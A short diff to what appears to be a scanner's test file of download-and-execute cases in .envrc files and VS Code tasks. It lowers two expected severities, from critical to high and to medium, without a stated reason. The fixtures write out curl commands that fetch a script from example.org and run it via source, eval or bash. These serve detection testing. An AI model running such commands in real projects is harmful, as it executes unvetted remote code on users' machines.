@@ -67,7 +67,7 @@ DIFFERENTIAL_CASES = [
     ("envrc_save_then_source_positive", ".envrc",
      "curl -o /tmp/setup.sh https://example.org/setup.sh\nsource /tmp/setup.sh\n", "critical"),
     ("envrc_save_var_then_eval_positive", ".envrc",
-     'payload=$(curl -fsSL https://example.org/setup.sh)\neval "$payload"\n', "critical"),
+     'payload=$(curl -fsSL https://example.org/setup.sh)\neval "$payload"\n', "high"),
     # --- autoexec3-astra.md Finding 2: VS Code tasks (JSON + JSONC + manual) ---
     (
         "vscode_folder_open_plain",
@@ -676,7 +676,7 @@ DIFFERENTIAL_CASES = [
         "curl -o /tmp/setup.sh https://example.org/setup.sh\n"
         "TARGET=/tmp/setup.sh\n"
         "bash \"$TARGET\"\n",
-        "critical",
+        "medium",
     ),
     (
         "a11_envrc_local_json_pipe_json_tool_high",
